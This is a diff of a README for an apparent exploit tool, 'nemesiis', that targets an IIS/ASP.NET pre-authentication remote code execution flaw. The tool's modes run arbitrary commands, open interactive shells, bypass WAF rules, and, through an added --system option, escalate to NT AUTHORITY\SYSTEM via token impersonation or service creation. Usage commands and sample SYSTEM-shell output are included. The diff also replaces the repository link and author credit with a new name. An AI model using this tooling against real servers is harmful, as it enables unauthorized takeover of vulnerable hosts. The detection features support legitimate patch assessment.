@@ -12,11 +12,11 @@
 
 **CVE-2026-142748 (NemesIIS)** is a critical pre-authentication remote code execution vulnerability in Microsoft IIS combined with classic ASP.NET on .NET Framework. An unauthenticated attacker can send a specially crafted URL that IIS routes through the WinSxS component store, causing ASP.NET to compile and execute attacker-controlled VB.NET code.
 
-- **CVSS:** 9.8 Critical  
-- **EPSS:** 0.99 (top 1% exploitation probability)  
-- **CISA KEV:** Yes - actively exploited in the wild  
-- **Wormable:** Yes - no credentials required  
-- **Patch:** December 8, 2026 .NET Framework Security Update  
+- **CVSS:** 9.8 Critical
+- **EPSS:** 0.99 (top 1% exploitation probability)
+- **CISA KEV:** Yes - actively exploited in the wild
+- **Wormable:** Yes - no credentials required
+- **Patch:** December 8, 2026 .NET Framework Security Update
 
 This tool covers the full assessment workflow - passive detection through active exploitation - in a single script.
 
@@ -25,11 +25,12 @@ This tool covers the full assessment workflow - passive detection through active
 
 | Mode | What it does |
 |---|---|
-| **Detection** | Passive IIS/ASP.NET fingerprinting (T1–T9), patch probe, WinSxS traversal probe |
+| **Detection** | Passive IIS/ASP.NET fingerprinting (T1-T9), patch probe, WinSxS traversal probe |
 | **Batch scan** | Multi-threaded scan of a URL list with CSV/JSON/HTML report output |
 | **Exploit check** | Confirms RCE via VB.NET X-Marker injection (no user command) |
 | **Command exec** | Runs arbitrary commands on the target via `WScript.Shell` |
 | **Interactive shell** | Persistent command shell on exploitable targets |
+| **SYSTEM escalation** | Auto-escalates to `NT AUTHORITY\SYSTEM` after exploit via `--system` |
 | **WAF bypass** | Case-alternation, backslash, and combo path variants to bypass WAF rules |
 | **Scan cache** | Caches detection results locally - exploit mode skips re-scanning |
 
@@ -52,8 +53,8 @@ pip install requests urllib3
 ## Installation
 
 ```bash
-git clone https://github.com/0xMadhusankha/nemesiis-poc-CVE-2026-142748.git
-cd nemesiis-poc-CVE-2026-142748
+git clone https://github.com/sp4rt3n/nemesiis.git
+cd nemesiis
 pip install requests urllib3
 python nemesiis.py --help
 ```
@@ -123,6 +124,48 @@ Shell aliases available inside the session:
 | `privs` | `whoami /priv` |
 | `groups` | `whoami /groups` |
 
+### NT AUTHORITY\SYSTEM escalation
+
+After confirming RCE, `--system` auto-detects the best privilege escalation method and escalates to `NT AUTHORITY\SYSTEM`:
+
+```bash
+python nemesiis.py -t https://target.example.com --exploit --system
+```
+
+With an interactive SYSTEM shell:
+
+```bash
+python nemesiis.py -t https://target.example.com --exploit --system --shell
+```
+
+**What it does:**
+
+1. Runs `whoami /priv` to enumerate available privileges
+2. Auto-selects escalation method:
+   - **SeImpersonatePrivilege** (most common on IIS app pools) — named pipe impersonation via inline C#
+   - **SeAssignPrimaryTokenPrivilege** — CreateProcessAsUser token swap
+   - **Fallback** — `sc.exe` service creation running as LocalSystem
+3. Verifies escalation with `whoami` — confirms `nt authority\system`
+4. Opens SYSTEM shell with prompt: `nemes[SYSTEM|cmd]@HOSTNAME>`
+
+Example output:
+
+```
+[*] Privilege check...
+    Current user  : iis apppool\pay
+    SeImpersonatePrivilege : ENABLED
+    Method selected        : Named pipe impersonation (C#)
+
+[*] Escalating to NT AUTHORITY\SYSTEM...
+[+] SYSTEM shell confirmed: nt authority\system
+
+  Privilege : SYSTEM (impersonate)
+  Host      : WIN-PAY01
+  OS        : Windows Server 2019 Standard (10.0.17763)
+
+nemes[SYSTEM|cmd]@WIN-PAY01>
+```
+
 ### WAF bypass
 
 ```bash
@@ -184,10 +227,13 @@ Exploit:
   -e, --exploit          Confirm RCE via VB.NET header marker
   --cmd COMMAND          Run command on exploitable target
   --shell                Interactive shell on exploitable target
+  --system               Escalate to NT AUTHORITY\SYSTEM after exploit
+                         (auto-detects: SeImpersonatePrivilege, service creation)
   --waf-bypass           Try WAF bypass path variants
   --arch x86|amd64|arm64|all   Filter WinSxS component list by CPU arch
   --fast                 Top 6 components only (faster)
   --exploit-mode header|body   Output mode (default: header)
+  --lang vb|cs|auto      Payload language (default: auto)
   --proxy URL            Proxy for exploit requests
 
 Cache:
@@ -224,7 +270,7 @@ Output:
 
 | Result | Meaning |
 |---|---|
-| `PATCHED` | HTTP 400 ≤16 bytes - IIS-level rejection confirmed |
+| `PATCHED` | HTTP 400 <=16 bytes - IIS-level rejection confirmed |
 | `UNPATCHED` | Build < MSRC fixed build - not patched |
 | `WAF BLOCKED` | WAF intercepted probe - does **not** mean patched |
 | `NOT DETECTED` | Server processed exploit-shaped path |
@@ -246,4 +292,4 @@ Apply all three updates:
 This tool is for **authorized security testing only**. Use it only on systems you own or have written authorization to test. Unauthorized use against any system is illegal. The developer accepts no liability for misuse.
 
 
-*xgh0st*
+*sp4rt3n*
